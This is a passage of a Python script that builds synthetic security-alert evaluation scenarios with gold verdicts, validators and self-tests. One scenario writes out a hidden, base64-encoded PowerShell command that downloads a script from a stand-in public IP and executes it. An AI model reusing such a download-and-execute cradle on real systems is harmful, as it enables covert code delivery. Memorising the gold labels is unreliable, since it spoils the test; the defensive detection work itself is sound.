+    "telemetry_gaps": ["current vendor endpoint list for 9.4", "hash of the 9.4 binary vs vendor publication", "DNS / TLS SNI",
+                       "owner and sharing status of 198.51.100.200", "flow volume / proxy record"],
+    "what_would_change": [
+        "an authentic, current 9.4 list containing the IP exactly -> medium TI mitigated (D-5) -> benign if nothing else",
+        "an authentic, current 9.4 list not containing it -> RF6 on the same observable as the TI match -> still one observable -> insufficient, high",
+        "the same listing from a vetted source with shared_infrastructure explicitly false -> corroboration-grade medium TI -> one U -> "
+        "still insufficient (a single U), triage high (visibility limitation)",
+        "HIGH-tier TI -> S2 -> malicious, compromise undetermined (R-6: a contact alone), critical; a vendor list does not change this "
+        "(S2 is never explained, and a vendor list is not an authorisation, so it cannot make the case conflicting)",
+        "a corroboration-grade indicator on another root -> M -> malicious"],
+    "alternative_outcomes": {"insufficient_evidence": "selected", "conflicting": "not reachable: no FULL-covered authorised action is involved",
+                             "malicious": "unverified medium TI never contributes to M (R-4)", "benign": "no applicable mitigation; unexplained TI"},
+    "label_sensitivity": {"verdict_c4_vs_c1": "INVARIANT", "reachable_verdicts": ["insufficient_evidence"],
+                          "d0_labels": {"G1": ["trusted_signed_software"], "G2": ["unknown_behaviour"]},
+                          "d0_verdict": "insufficient_evidence", "d0_equals_gold": True, "c4_can_beat_d0": False},
+    "changes_from_v3": ["dataset renamed (v4); events unchanged in content",
+                        "TI match graded (R-4): medium tier, UNVERIFIED grade (community source, sharing unknown) -> non-contributing",
+                        "document_sha256 of the vendor list re-declared as AEGIS-derived (every hash field must be AEGIS-derived)",
+                        "gold re-derived: unchanged (insufficient_evidence / undetermined / high)"],
+    "events": evs})
+
+# 5 ---------------------------------------------------------------------------------------- change window + public download
+ds = "v4draft05_change_window_public_download"
+script5 = ("(New-Object Net.WebClient).DownloadFile('http://198.51.100.23/inv.ps1','C:\\Users\\Public\\inv.ps1'); "
+           "& 'C:\\Users\\Public\\inv.ps1'")
+cmd5 = "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand " + b64ps(script5)
+G5 = "{3e7d2b90-88c1-65fd-7d02-000000003f00}"
+PXY = "synthetic_schema: AEGIS normalised transparent-proxy record"
+evs = [
+    ev(ds, 1, "2026-03-21T15:00:00Z", provider="ITSM", category="change_record",
+       metadata={"change_id": "CHG-2335", "status": "approved", "window_start": "2026-03-22T09:00:00Z", "window_end": "2026-03-22T13:00:00Z",
+                 "scope_hosts": ["ws44"], "mechanism": "ConfigMgr", "mechanism_images": ["ccmexec.exe"],
+                 "description": "ConfigMgr inventory script rollout",
+                 "field_provenance": prov(change_id=ITSM, status=ITSM, window_start=ITSM, window_end=ITSM, scope_hosts=ITSM,
+                                          mechanism=ITSM, mechanism_images=ITSM, description=ITSM)}),
+    ev(ds, 2, "2026-03-22T10:21:07Z", event_id=1, hostname="ws44", username="NT AUTHORITY\\SYSTEM", process_name=PS, process_id=6602,
+       parent_process=CCM, parent_process_id=2210, command_line=cmd5, provider="Microsoft-Windows-Sysmon",
+       channel="Microsoft-Windows-Sysmon/Operational", category="process_creation",
+       metadata={"EventRecordID": 990411, "ProcessGuid": G5, "IntegrityLevel": "System"}),
+    ev(ds, 3, "2026-03-22T10:21:09Z", event_id=3, hostname="ws44", username="NT AUTHORITY\\SYSTEM", process_name=PS, process_id=6602,
+       source_ip="10.30.4.44", dest_ip="198.51.100.23", dest_port=80, provider="Microsoft-Windows-Sysmon",
+       channel="Microsoft-Windows-Sysmon/Operational", category="network_connection", metadata={"EventRecordID": 990412, "ProcessGuid": G5}),
+    ev(ds, 4, "2026-03-22T10:21:09Z", source_ip="10.30.4.44", dest_ip="198.51.100.23", dest_port=80, provider="WebProxy", category="proxy_http",
+       metadata={"source_record_id": "pxy-20260322-0004411", "proxy_mode": "transparent", "method": "GET",
+                 "url": "http://198.51.100.23/inv.ps1", "status": 200, "bytes_received": 4812, "content_type": "text/plain"}),
+    ev(ds, 5, "2026-03-22T10:21:10Z", event_id=11, hostname="ws44", username="NT AUTHORITY\\SYSTEM", process_name=PS, process_id=6602,
+       provider="Microsoft-Windows-Sysmon", channel="Microsoft-Windows-Sysmon/Operational", category="file_creation",
+       metadata={"EventRecordID": 990413, "ProcessGuid": G5, "TargetFilename": "C:\\Users\\Public\\inv.ps1"}),
+]
+U = by_uid(evs)
+f5 = command_features(cmd5)
+assert f5.encoded_command and f5.download_cradle and f5.hidden_window and f5.decoded_text == script5 and f5.ips == ["198.51.100.23"]
+st5 = activity_states(U[f"{ds}:2"], evs)
+assert st5["download_attempted"] and st5["transfer_confirmed"] and st5["transfer_evidence_uids"] == [f"{ds}:4"], st5
+assert st5["file_written_at_entailed_path_uids"] == [f"{ds}:5"] and st5["execution_instructed"], st5
+assert st5["download_requested"] and not st5["execution_observed"] and not st5["harmful_execution_confirmed"], st5
+# R-5: the stager's own process start (event 2) is never counted as execution of the downloaded content
+assert f"{ds}:2" not in st5["execution_evidence_uids"]
+assert st5["concealment"] == ["encoded_command", "hidden_window"] and st5["connection_to_cradle_host_uids"] == [f"{ds}:3"]
+assert len({process_identity(U[f"{ds}:{n}"], evs) for n in (2, 3, 5)}) == 1
+cov5, dims5 = change_applicability(U[f"{ds}:1"], U[f"{ds}:2"])
+assert cov5 == "PARTIAL" and dims5["principal"] == "undeclared" and dims5["action"] == "undeclared", (cov5, dims5)
+rf5 = red_flags(evs)
+assert rf_view(rf5) == {f"{ds}:2": ["RF1_download_cradle", "RF2_hidden_window"],
+                        f"{ds}:3": ["RF4_public_destination_of_encoded_or_cradle_process"],
+                        f"{ds}:5": ["RF5_script_or_executable_in_user_writable_path"]}, rf5
+assert rf_roots(rf5) == [f"PI:ws44|guid:{G5}"]
+S.append({
+    "draft_id": ds, "title": "During a ConfigMgr change window, CcmExec-launched hidden PowerShell downloads a script from a public IP and instructs its execution",
+    "gold": {"verdict": "insufficient_evidence", "compromise_assessment": "undetermined", "triage_priority": "high"},
+    "telemetry_groups": [
+        {"group": "G1", "event_uids": [f"{ds}:2"], "behaviour_instance": "process start (ProcessGuid ...3f00)",
+         "summary": "CcmExec -> powershell -WindowStyle Hidden -EncodedCommand (decodes to DownloadFile http://198.51.100.23/inv.ps1 -> C:\\Users\\Public\\inv.ps1; & that file)",
+         "expected_labels": ["ingress_tool_transfer", "obfuscated_command"],
+         "acceptable_labels": ["ingress_tool_transfer", "obfuscated_command", "command_interpreter_execution"],
+         "incorrect_labels_note": "sanctioned_admin_activity is wrong for this group and carries no weight"},
+        {"group": "G2", "event_uids": [f"{ds}:3", f"{ds}:4"], "behaviour_instance": "one network behaviour: connection + its HTTP transaction",
+         "summary": "powershell (same instance) -> 198.51.100.23:80; transparent proxy GET /inv.ps1 200, 4,812 bytes",
+         "expected_labels": ["ingress_tool_transfer"], "acceptable_labels": ["ingress_tool_transfer", "unknown_behaviour", "command_interpreter_execution"]},
+        {"group": "G3", "event_uids": [f"{ds}:5"], "behaviour_instance": "file write at the path named in the command",
+         "summary": r"powershell (same instance) creates C:\Users\Public\inv.ps1",
+         "expected_labels": ["ingress_tool_transfer"], "acceptable_labels": ["ingress_tool_transfer", "unknown_behaviour"]}],
+    "context_records": [{"record": "X1", "event_uids": [f"{ds}:1"], "kind": "change_record",
+                         "facts": "approved change: ws44, 09:00-13:00, ConfigMgr/ccmexec.exe; no principal, no approved action, no destinations"}],
+    "context_applicability": [{"record": "X1", "applies_to": f"{ds}:2", "result": cov5, "dimensions": dims5,
+                               "note": "PARTIAL: cannot explain the activity; equally, it is not evidence of malicious intent"}],
+    "provenance": {"process_identity": st5["process_identity"], "red_flag_roots": rf_roots(rf5),
+                   "entailment": "the destination and the file path appear literally in the decoded command"},
+    "expected_indicators": [
+        {"id": "P2", "tier": "suspicious pattern (one indicator; does not establish M alone)", "refs": [f"{ds}:2", f"{ds}:3", f"{ds}:4", f"{ds}:5"],
+         "anchor": "G1 labelled ingress_tool_transfer or obfuscated_command",
+         "facts": "download + execute instructed; connection from the same instance to the cradle host within 2 s; concealment; transfer confirmed"}],
+    "expected_red_flags": rf_view(rf5),
+    "activity_states": {k: st5[k] for k in ("download_requested", "download_attempted", "transfer_confirmed", "execution_instructed",
+                                             "execution_observed", "harmful_execution_confirmed")},
+    "aggregation_path": ("AGG-2.2: P2 is established as a suspicious pattern (one indicator; R-1/P2 rule: an SP never establishes M "
+                         "alone). All red flags share its root, so none corroborates it. There is no independent positive corroboration "
+                         "(no TI of high tier or corroboration-grade medium tier, no payload analysis, no harmful action attributable to "
+                         "executed content). The change is PARTIAL: no benign explanation, no evidence of intent -> no M -> V4 "
+                         "insufficient_evidence."),
+    "compromise_path": ("COMP-1.2: maliciousness is not established, so no compromise level applies -> undetermined. Activity states are "
+                        "reported separately: download requested, download attempted, transfer confirmed, execution instructed; "
+                        "execution NOT observed (R-5: the stager's own process start is not execution of the downloaded content); "
+                        "harmful execution not confirmed. Neither transfer confirmation nor execution instruction establishes "
+                        "execution or compromise."),
+    "triage_path": ("TRIAGE-2.2 T2 high (R-3): an unexplained suspicious pattern. T1 critical is NOT met: no execution of the "
+                    "downloaded content is observed, no known malicious content, no S, no M-establishing pattern, compromise not "
+                    "probable/confirmed, and the uncovered red flags sit on one provenance root (fewer than 3)."),
+    "evidence_for": [
+        {"claim": "a concealed download-and-execute command ran under the ConfigMgr client", "refs": [f"{ds}:2"], "check": "decoded DownloadFile + &; encoded + hidden"},
+        {"claim": "content was transferred to the host", "refs": [f"{ds}:3", f"{ds}:4", f"{ds}:5"], "check": "connection; HTTP 200, 4,812 bytes; file at target path"},
+        {"claim": "no record explains this action, and nothing shows what the content did", "refs": [f"{ds}:1"], "check": "PARTIAL; no execution evidence"}],
+    "evidence_against": [
+        {"claim": "for 'insufficient': the pattern is strongly suspicious and its context is unapproved; many analysts would call it malicious",
+         "refs": [f"{ds}:2", f"{ds}:3"]},
+        {"claim": "for 'insufficient': the activity falls in an approved ConfigMgr window for this host, so a legitimate but undocumented script is possible",
+         "refs": [f"{ds}:1", f"{ds}:2"]}],
+    "telemetry_gaps": ["PowerShell script-block logging (would show inv.ps1 content and execution)", "hash/content of inv.ps1",
+                       "ConfigMgr script approval and status records for ws44", "reputation and owner of 198.51.100.23"],
+    "what_would_change": [
+        "verdict -> malicious (any ONE of): a high-tier TI match (S2) on 198.51.100.23 or on the inv.ps1 hash; a corroboration-grade "
+        "medium TI match on either (vetted source, exact, relevant, <= 90 days, confidence >= medium, shared_infrastructure explicitly "
+        "false); a malicious payload-analysis result for inv.ps1 (context kind to be defined before the freeze); or an independent "
+        "supported U on a different root and observable. NOT sufficient: an unverified/community medium TI match, more red flags on "
+        "the same root, transfer confirmation, or execution instruction",
+        "compromise -> attempted: maliciousness established (above) while execution of inv.ps1 is still not observed (download attempted "
+        "or transfer confirmed is the attempt evidence)",
+        "compromise -> probable: maliciousness established AND execution of inv.ps1 observed (PowerShell 4104 script-block record for "
+        "that path/content, a process whose image or script argument is the file, or an AMSI/EDR execution record)",
+        "compromise -> confirmed: harmful execution confirmed (execution observed AND an S, M-establishing pattern, or corroborated U "
+        "attributable to the executed content)",
+        "triage -> critical: execution of inv.ps1 observed (even before maliciousness is established), known malicious content (S2 on "
+        "the payload hash or a malicious payload-analysis result), any S, or >= 3 distinct uncovered red-flag roots",
+        "verdict -> benign: an approval that FULLY covers this exact script text (content-linked; destination and path entailed) and is "
+        "consistent with what ran",
+        "verdict -> conflicting: such a FULL approval plus independently established harmful activity outside its scope, linked to it"],
+    "alternative_outcomes": {
+        "insufficient_evidence": "selected: one suspicious pattern, no independent positive malicious evidence, no explanation",
+        "malicious": "rejected: would need positive malicious evidence beyond an unauthorised-looking download (D-13 principle)",
+        "conflicting": "rejected: PARTIAL context is not legitimate authorisation",
+        "benign": "rejected: no applicable explanation; uncovered red flags"},
+    "label_sensitivity": {"verdict_c4_vs_c1": "INVARIANT", "reachable_verdicts": ["insufficient_evidence"],
+                          "triage_c4_vs_c1": ("INVARIANT (high with a supported anchor on G1 via the unexplained SP; high without it "
+                                              "via the uncovered red flags)"),
+                          "d0_labels": {"G1": ["ingress_tool_transfer", "obfuscated_command", "command_interpreter_execution"],
+                                        "G2": ["unknown_behaviour"], "G3": ["unknown_behaviour"]},
+                          "d0_verdict": "insufficient_evidence", "d0_equals_gold": True, "c4_can_beat_d0": False},
+    "changes_from_v3": [
+        "dataset renamed (v4); events unchanged in content",
+        "triage critical -> high (R-3): critical now requires observed execution, known malicious content or another enumerated "
+        "high-impact condition; transfer confirmed + execution instructed is not one",
+        "upgrade paths made exact (R-4: only high-tier or corroboration-grade medium TI, payload analysis, or an independent supported U)",
+        "R-5 asserted: the stager's own process start is not execution evidence for the downloaded content",
+        "triage label sensitivity: now INVARIANT (was sensitive)"],
+    "events": evs})
+
+
+# ================================================================================================ validators
+def validate_context_provenance(sid: str, e: dict) -> None:
+    md = e.get("metadata") or {}
+    fp = md.get("field_provenance")
+    assert isinstance(fp, dict), f"{sid} {e['event_uid']}: context record lacks field_provenance"
+    keys = set(md) - {"field_provenance"}
+    assert set(fp) == keys, f"{sid} {e['event_uid']}: field_provenance must cover exactly the record's fields: {sorted(keys ^ set(fp))}"
+    for k, v in fp.items():
+        assert isinstance(v, str) and v.startswith(PROVENANCE_PREFIXES), f"{sid} {e['event_uid']}: bad provenance for {k}: {v!r}"
+    allowed = CONFIGMGR_DOCUMENTED.get(e["category"])
+    if allowed is not None:
+        undocumented_native = [k for k, v in fp.items() if v.startswith("documented:") and k not in allowed]
+        assert not undocumented_native, f"{sid} {e['event_uid']}: fields claimed as documented ConfigMgr fields: {undocumented_native}"
+    # every hash-like field must be declared AEGIS-derived (no product-native hash is asserted anywhere)
+    bad_hash = [k for k in keys if HASH_FIELD.search(k) and not fp[k].startswith("aegis_derived:")]
+    assert not bad_hash, f"{sid} {e['event_uid']}: hash fields not declared aegis_derived: {bad_hash}"
+    # ConfigMgr records never carry a script identifier / hash / version field (none is documented), whatever its provenance
+    if e["category"] in CONFIGMGR_KINDS:
+        ids = [k for k in keys if SCRIPT_ID_FIELD.search(k) or HASH_FIELD.search(k)]
+        assert not ids, f"{sid} {e['event_uid']}: script identifier/hash fields on a ConfigMgr record: {ids}"
+    if e["category"] == "approved_script_content":
+        assert sha(md["script_text"]) == md["script_text_sha256_derived"], f"{sid} {e['event_uid']}: derived hash does not recompute"
+
+
+def validate_scenario(s: dict) -> None:
+    sid = s["draft_id"]
+    for k in REQUIRED_SECTIONS:
+        assert k in s, f"{sid}: missing required section {k}"
+    g = s["gold"]
+    assert g["verdict"] in VERDICTS and g["compromise_assessment"] in COMPROMISE and g["triage_priority"] in TRIAGE, f"{sid}: invalid gold {g}"
+    # COMP-1.2 / TRIAGE-2.2 invariants on gold (consistency checks, not a policy engine)
+    expected_comp = {"benign": {"none_observed"}, "insufficient_evidence": {"undetermined"}, "conflicting": {"undetermined"},
+                     "malicious": {"attempted", "probable", "confirmed", "undetermined"}}
+    assert g["compromise_assessment"] in expected_comp[g["verdict"]], f"{sid}: compromise {g['compromise_assessment']} with verdict {g['verdict']}"
+    if g["verdict"] == "benign":
+        assert g["triage_priority"] == "low", f"{sid}: benign must be low triage"
+    if g["compromise_assessment"] in {"probable", "confirmed"}:
+        assert g["triage_priority"] == "critical", f"{sid}: probable/confirmed compromise must be critical"
+    if g["verdict"] in {"malicious", "conflicting"}:
+        assert g["triage_priority"] in {"high", "critical"} or (g["verdict"] == "malicious" and g["compromise_assessment"] == "attempted"
+                                                                and s.get("attempted_only_p1")), f"{sid}: D-17 violated"
+    for e in s["events"]:
+        check_event(e)
+    uids = [e["event_uid"] for e in s["events"]]
+    assert len(uids) == len(set(uids)), f"{sid}: duplicate event uids"
+    assert all(u.startswith(sid + ":") and e["dataset"] == sid for u, e in zip(uids, s["events"])), f"{sid}: foreign uid/dataset"
+    evs = s["events"]
+    for i, a in enumerate(evs):
+        for b in evs[i + 1:]:
+            st = duplicate_status(a, b)
+            assert st == "distinct", f"{sid}: {a['event_uid']} / {b['event_uid']} are a record {st}"
+    members = [u for g in s["telemetry_groups"] for u in g["event_uids"]] + [u for c in s["context_records"] for u in c["event_uids"]]
+    assert sorted(members) == sorted(uids), f"{sid}: groups/context records must partition the events"
+    U = by_uid(evs)
+    for c in s["context_records"]:
+        assert c["kind"] in CONTEXT_KINDS and all(U[u]["category"] == c["kind"] for u in c["event_uids"]), f"{sid}: context kind mismatch"
+        for u in c["event_uids"]:
+            validate_context_provenance(sid, U[u])
+    for g in s["telemetry_groups"]:
+        assert all(U[u]["category"] not in CONTEXT_KINDS for u in g["event_uids"]), f"{sid} {g['group']}: context record in a telemetry group"
+        for k in ("expected_labels", "acceptable_labels", "acceptable_labels_c3_c4"):
+            bad = set(g.get(k, [])) - LABELS
+            assert not bad, f"{sid} {g['group']}: labels outside the taxonomy: {bad}"
+        assert set(g["expected_labels"]) <= set(g["acceptable_labels"]), f"{sid} {g['group']}: expected not acceptable"
+    refs = [u for x in s["evidence_for"] for u in x["refs"]] + [u for x in s["evidence_against"] for u in x["refs"]]
+    refs += [u for x in s["expected_indicators"] for u in x.get("refs", [])] + list(s["expected_red_flags"])
+    refs += [x["applies_to"] for x in s["context_applicability"]] + list(s.get("contextual_features_not_red_flags", {}))
+    bad = [r for r in refs if r not in U]
+    assert not bad, f"{sid}: references not in this scenario: {bad}"
+
+
+for s in S:
+    validate_scenario(s)
+    s["content_sha256"] = hashlib.sha256(json.dumps({k: v for k, v in s.items() if k != "content_sha256"},
+                                                    sort_keys=True).encode("utf-8")).hexdigest()
+
+DOC = {"status": "DRAFT_FOR_INDEPENDENT_REVIEW", "revision": "v4", "design_revision": "rev 4.2",
+       "role": ("development / policy-validation cases (approved option A). NOT confirmatory held-out data: written together with "
+                "the policies; D0 reproduces every expected verdict."),
+       "supersedes": "qwen_roles_drafts_v3.json (kept unchanged; v0, v1 and v2 also kept)",
+       "authored_by": "AI assistant (Claude), 2026-11-30", "use_restrictions": "never used for prompt, taxonomy or aggregation tuning",
+       "policy_versions": POLICY_VERSIONS,
+       "taxonomy": TAXONOMY,
+       "configmgr_sources_checked": [CM_SCRIPTS, CM_LOGS],
+       "address_convention": "RFC 5737 documentation ranges stand in for public internet addresses",
+       "summary": {"gold": {s["draft_id"]: s["gold"] for s in S},
+                   "verdict_label_sensitive_c4_vs_c1": [s["draft_id"] for s in S if s["label_sensitivity"]["verdict_c4_vs_c1"] == "SENSITIVE"],
+                   "d0_equals_gold": sum(s["label_sensitivity"]["d0_equals_gold"] for s in S),
+                   "c4_can_beat_d0": sum(s["label_sensitivity"]["c4_can_beat_d0"] for s in S)},
+       "scenarios": S}
+TEXT = json.dumps(DOC, indent=1, ensure_ascii=False) + "\n"
+
+
+def check_prior_versions() -> None:
+    for name, prefix in PRIOR.items():
+        h = hashlib.sha256((HERE / name).read_bytes()).hexdigest()
+        assert h.startswith(prefix), f"prior draft {name} changed (sha256 {h[:16]} != {prefix}); refusing to continue"
+
+
+def write_guarded(path: Path, data: bytes, force: bool) -> None:
+    assert path.name not in PRIOR, f"refusing to write a prior draft version: {path.name}"
+    old = path.read_bytes() if path.exists() else None
+    if old is not None and old != data and not force:
+        raise SystemExit(f"REFUSING: {path.name} exists with different content; review the diff and rerun with --force")
+    path.write_bytes(data)
+
+
+def selftest() -> None:
+    """Negative tests (each corrupted copy must be rejected) and positive identity tests. Writes only to a temp directory."""
+    s0, s2 = S[4], S[1]
+    cases = []
+    c = copy.deepcopy(s0); c["events"][1]["hostnme"] = "ws44"; cases.append(("unknown event key (silent field loss)", c))
+    c = copy.deepcopy(s0); c["events"][1]["process_id"] = "not-an-int"; cases.append(("schema type violation", c))
+    c = copy.deepcopy(s0); c["evidence_for"][0]["refs"] = [f"{S[0]['draft_id']}:1"]; cases.append(("foreign reference", c))
+    c = copy.deepcopy(s0); c["telemetry_groups"][2]["event_uids"] = []; cases.append(("partition broken", c))
+    c = copy.deepcopy(s0); c["events"].append(dict(copy.deepcopy(c["events"][2]), event_uid=f"{s0['draft_id']}:99",
+                                                   record_ref="reingest.jsonl#1"))
+    c["telemetry_groups"][1]["event_uids"].append(f"{s0['draft_id']}:99"); cases.append(("re-ingested duplicate record", c))
+    c = copy.deepcopy(s0); c["events"][2]["metadata"]["EventRecordID"] = 990411
+    c["events"][2]["channel"] = c["events"][1]["channel"]; c["events"][2]["provider"] = c["events"][1]["provider"]
+    cases.append(("record-identity collision (same computer/channel/provider/EventRecordID, different content)", c))
+    c = copy.deepcopy(s0); c["telemetry_groups"][0]["expected_labels"] = ["malware_beacon"]; cases.append(("label outside taxonomy", c))
+    c = copy.deepcopy(s0); c["gold"]["verdict"] = "suspicious"; cases.append(("invalid gold enum", c))
+    c = copy.deepcopy(s0); c["gold"]["compromise_assessment"] = "probable"; cases.append(("compromise level without malicious verdict", c))
+    c = copy.deepcopy(s0); del c["telemetry_gaps"]; cases.append(("missing analysis section", c))
+    c = copy.deepcopy(s0); c["telemetry_groups"][0]["event_uids"].append(c["context_records"][0]["event_uids"][0])
+    c["context_records"] = []; cases.append(("context record inside a telemetry group", c))
+    c = copy.deepcopy(s0); c["events"][1]["timestamp"] = "2026-03-22T10:21:07"; cases.append(("timezone-less timestamp", c))
+    c = copy.deepcopy(s2); c["events"][2]["metadata"]["ScriptGuid"] = "5C1F2A9E"
+    c["events"][2]["metadata"]["field_provenance"]["ScriptGuid"] = "documented: Scripts.log field"
+    cases.append(("undocumented field claimed as a documented ConfigMgr field", c))
+    c = copy.deepcopy(s2); del c["events"][0]["metadata"]["field_provenance"]["mechanism_images"]
+    cases.append(("context field without declared provenance", c))
+    c = copy.deepcopy(s2); c["events"][2]["metadata"]["ScriptHash"] = "ab12"
+    c["events"][2]["metadata"]["field_provenance"]["ScriptHash"] = "aegis_derived: claimed derived"
+    cases.append(("script hash field on Scripts.log activity even when declared derived", c))
+    c = copy.deepcopy(s2); c["events"][1]["metadata"]["content_sha256"] = "ab12"
+    c["events"][1]["metadata"]["field_provenance"]["content_sha256"] = "documented: approval content hash"
+    cases.append(("hash field on a ConfigMgr approval record claimed as documented", c))
+    c = copy.deepcopy(s2); c["events"][6]["metadata"]["script_text"] += " ; Remove-Item C:\\x"
+    cases.append(("approved-content export whose derived hash does not recompute", c))
+    c = copy.deepcopy(s2); c["events"][6]["metadata"]["field_provenance"]["script_text"] = "documented: approver export"
+    cases.append(("approved-content export claimed as documented (approver view/export is not documented)", c))
+    c = copy.deepcopy(s0); c["gold"]["triage_priority"] = "medium"; c["gold"]["verdict"] = "malicious"
+    c["gold"]["compromise_assessment"] = "attempted"; cases.append(("malicious below high without attempted-only P1 (D-17)", c))
+    c = copy.deepcopy(s2); c["gold"]["triage_priority"] = "high"; cases.append(("benign with non-low triage", c))
+    ok = True
+    for name, bad in cases:
+        try:
+            validate_scenario(bad)
+            print("FAIL (accepted):", name); ok = False
+        except Exception as ex:  # noqa: BLE001 - pydantic ValidationError or AssertionError
+            print("PASS (rejected):", name, "->", type(ex).__name__)
+    # positive identity tests: EventRecordID alone is not an identity; 4688 + Sysmon 1 merge only when all keys match
+    a = S[4]["events"][1]; b = dict(copy.deepcopy(a), channel="Security", provider="Microsoft-Windows-Security-Auditing")
+    r = duplicate_status(a, b); print("PASS" if r == "distinct" else "FAIL", "(same EventRecordID, different channel/provider -> distinct):", r)
+    ok &= r == "distinct"
+    s1 = dict(copy.deepcopy(a), event_id=1); s4688 = dict(copy.deepcopy(a), event_id=4688, channel="Security",
+                                                          provider="Microsoft-Windows-Security-Auditing", timestamp="2026-03-22T10:21:08Z")
+    m1 = same_process_start(s1, s4688)
+    m2 = same_process_start(s1, dict(s4688, parent_process_id=9999))
+    m3 = same_process_start(s1, dict(s4688, timestamp="2026-03-22T10:21:12Z"))
+    print("PASS" if (m1, m2, m3) == (True, False, False) else "FAIL", "(4688<->Sysmon 1 merge: all keys / parent differs / dt 5 s):", (m1, m2, m3))
+    ok &= (m1, m2, m3) == (True, False, False)
+    t = copy.deepcopy(S[3]["events"][3]); del t["metadata"]["confidence"]
+    r = ti_tier(t, S[3]["events"][2])[0]; print("PASS" if r == "low" else "FAIL", "(malformed TI record -> low):", r); ok &= r == "low"
+    lst = copy.deepcopy(S[3]["events"][4]); lst["metadata"]["covers_versions"] = ["9.4"]; lst["metadata"]["source"] = "forum_post"
+    r = endpoint_list_applicability(lst, S[3]["events"][2], S[3]["events"][1])[0]
+    print("PASS" if r == "NOT_COVERING" else "FAIL", "(non-authentic vendor list -> NOT_COVERING):", r); ok &= r == "NOT_COVERING"
+    # R-4 TI grading: vetted + explicitly unshared -> corroboration grade; unknown sharing stays unverified
+    t = copy.deepcopy(S[3]["events"][3]); t["metadata"]["source_reliability"] = "isac"
+    g1 = ti_tier(t, S[3]["events"][2])[2]; t["metadata"]["shared_infrastructure"] = False; g2 = ti_tier(t, S[3]["events"][2])[2]
+    print("PASS" if (g1, g2) == ("unverified", "corroboration_grade") else "FAIL", "(TI grade: isac+sharing unknown / isac+unshared):", (g1, g2))
+    ok &= (g1, g2) == ("unverified", "corroboration_grade")
+
+    # ConfigMgr linkage (CTX-1.2): exact identity only through runtime content == approved export reached by attachment reference
+    E2 = S[1]["events"]
+
+    def cm(change=None, proc=None, approvals=None, contents=None):
+        return change_applicability(change or E2[0], proc or E2[3], approvals=approvals if approvals is not None else [E2[1]],
+                                    statuses=[E2[5]], contents=contents if contents is not None else [E2[6]])
+    expect = []
+    dup = copy.deepcopy(E2[1]); dup["metadata"].update(approval_state="Denied", author="CORP\\mallory", approver="CORP\\asmith")
+    r = cm(approvals=[E2[1], dup]); expect.append(("duplicate-name Denied script beside the approved one -> FULL, name-level only",
+                                                   (r[0], r[1]["product_approval_corroborating"], r[1]["same_name_approval_records"]),
+                                                   ("FULL", "name_consistent_not_exact", 2)))
+    r = cm(approvals=[dup]); expect.append(("only a Denied script of that name -> corroboration contradicts", r[0], "CONTRADICTED"))
+    self_ok = copy.deepcopy(E2[1]); self_ok["metadata"]["approver"] = self_ok["metadata"]["author"]
+    r = cm(approvals=[self_ok]); expect.append(("only a self-approved script of that name -> CONTRADICTED", r[0], "CONTRADICTED"))
+    filep = dict(copy.deepcopy(E2[3]), command_line=r"powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\CCM\ScriptStore\inv.ps1")
+    r = cm(proc=filep); expect.append(("executed content not visible (file launch, no 4104) -> PARTIAL", (r[0], r[1]["action"]),
+                                       ("PARTIAL", "not_observable")))
+    other = dict(copy.deepcopy(E2[3]), command_line="powershell.exe -NoProfile -EncodedCommand " + b64ps("Get-Service | Stop-Service"))
+    r = cm(proc=other); expect.append(("executed content differs from the approved export -> CONTRADICTED", (r[0], r[1]["action"]),
+                                       ("CONTRADICTED", "mismatch")))
+    noref = copy.deepcopy(E2[0]); del noref["metadata"]["approved_actions"][0]["approved_content_ref"]
+    r = cm(change=noref); expect.append(("approved action reachable only by script name -> DEFECTIVE (never FULL)", (r[0], r[1]["action"]),
+                                         ("DEFECTIVE", "defective")))
+    r = cm(contents=[]); expect.append(("approved export missing -> DEFECTIVE", r[0], "DEFECTIVE"))
+    r = cm(contents=[E2[6], copy.deepcopy(E2[6])]); expect.append(("two exports under one attachment reference -> DEFECTIVE", r[0], "DEFECTIVE"))
+    same_prov = dict(copy.deepcopy(E2[3]), provider="ITSM")
+    r = cm(proc=same_prov); expect.append(("agreeing 'telemetry' from the context provider itself -> not FULL (R-7)",
+                                           (r[0], r[1]["independent_telemetry"]), ("PARTIAL", "not_observable")))
+    for name, got, want in expect:
+        print("PASS" if got == want else "FAIL", f"({name}):", got); ok &= got == want
+    with tempfile.TemporaryDirectory() as d:
+        p = Path(d) / OUT.name; p.write_bytes(b"different")
+        try:
+            write_guarded(p, b"new", force=False); print("FAIL (overwrote without --force)"); ok = False
+        except SystemExit:
+            print("PASS (refused overwrite without --force)")
+        for prior in PRIOR:
+            try:
+                write_guarded(Path(d) / prior, b"x", force=True); print("FAIL (wrote a prior version)", prior); ok = False
+            except AssertionError:
+                print("PASS (refused to write prior version even with --force):", prior)
+    if not ok:
+        raise SystemExit("SELFTEST FAILED")
+    print("SELFTEST OK")
+
+
+SUPERSEDED = re.compile(r"\b(AGG-2\.[01]|COMP-1\.[01]|TRIAGE-2\.[01]|CTX-1\.[01])\b")
+TRIAGE_ORDER = ("low", "medium", "high", "critical")
+
+
+def md_table(text: str, heading: str) -> list[list[str]]:
+    """Rows (cells stripped of ** and backticks) of the first markdown table after the given heading, up to the next heading."""
+    start = text.index(heading)
+    nxt = re.search(r"^#{2,3} ", text[start + len(heading):], re.M)
+    block = text[start: start + len(heading) + (nxt.start() if nxt else len(text))]
+    rows = []
+    for line in block.splitlines():
+        if line.startswith("|") and not re.match(r"^\|[\s\-|:]+\|$", line):
+            rows.append([c.strip().replace("**", "").replace("`", "") for c in line.strip().strip("|").split("|")])
+    return rows[1:]   # drop the header row
+
+
+def audit_doc() -> None:
+    """Read-only consistency audit of the design document against itself, the stated invariants and the v4 drafts."""
+    text = DESIGN_DOC.read_text(encoding="utf-8")
+    problems, notes = [], []
+    for m in SUPERSEDED.finditer(text):
+        problems.append(f"superseded policy version referenced: {m.group(0)} at offset {m.start()}")
+    for k, v in POLICY_VERSIONS.items():
+        if k != "status" and v not in text:
+            problems.append(f"current policy version {v} not stated in the document")
+    table = {}
+    for r in md_table(text, "### 5.10"):
+        if len(r) != 6:
+            problems.append(f"decision-table row with {len(r)} cells: {r[:2]}"); continue
+        rid, combo, v, c, t, path = r
+        table[rid] = (v, c, t, path)
+        if v not in VERDICTS or c not in COMPROMISE or t not in TRIAGE:
+            problems.append(f"row {rid}: invalid output {v} / {c} / {t}"); continue
